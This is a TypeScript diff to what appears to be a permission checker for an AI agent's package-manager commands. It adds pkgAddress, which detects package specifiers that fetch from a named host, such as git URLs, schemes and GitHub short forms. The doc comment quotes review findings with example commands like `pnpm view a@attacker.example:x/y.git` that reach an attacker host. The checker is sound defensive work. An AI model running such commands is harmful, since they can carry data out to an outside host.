@@ -104,9 +104,24 @@ export function strangePmOption(words: string[], from: number, to: number, pm: s
   return null;
 }
 
-/** A package named by where it is fetched from rather than by its name, or a registry the agent chose: asking it reaches a
- *  computer the words name, and the address can carry anything out. */
-export const PKG_ADDRESS = /:\/\/|^(git\+|git@|github:|gitlab:|bitbucket:|gist:|file:)|@(git\+|https?:|file:|github:|git@)/;
+const SCHEME = /^(?:git\+)?[a-z][a-z0-9+.-]*:/i;
+const ARCHIVE = /\.(?:tgz|tar\.gz|tar)$/i;
+
+/** A package named by where it is fetched from rather than by its name: asking it reaches a computer the words name, and
+ *  the address can carry anything out. Read as npm-package-arg reads a package's words (item 287b, the fifth review of
+ *  #1221, where `pnpm view a@attacker.example:x/y.git`, `pnpm view x@gitlab:a/b` and `pnpm view owner/repo` each asked a
+ *  host by git): a scheme (`git+ssh:`, `gitlab:`, `sourcehut:`), a host after any user (`a@host.example:x/y.git`), a
+ *  slash or an archive in a name that is not a scope's (`owner/repo` is GitHub's short form), or a scheme, a slash or an
+ *  archive after the `@` that ends a name (`x@gitlab:a/b`, `x@owner/repo`). A scope's own `@`, and a version or a tag
+ *  after a name (`@scope/pkg@1.2.3`, `react@19`), are none. */
+export function pkgAddress(word: string): boolean {
+  if (word.includes("://") || SCHEME.test(word) || /^[^@]+@[^:.]+\.[^:]+:.+$/i.test(word)) return true;
+  const end = word.indexOf("@", word.startsWith("@") ? 1 : 0);
+  const name = end > 0 ? word.slice(0, end) : word;
+  if (!name.startsWith("@") && (/[\\/]/.test(name) || ARCHIVE.test(name))) return true;
+  const spec = end > 0 ? word.slice(end + 1) : "";
+  return SCHEME.test(spec) || /[\\/]/.test(spec) || ARCHIVE.test(spec);
+}
 
 /** A package manager's own subcommands: none of them runs a script of the project's by its name. */
 export const PM_OWN = new Set([
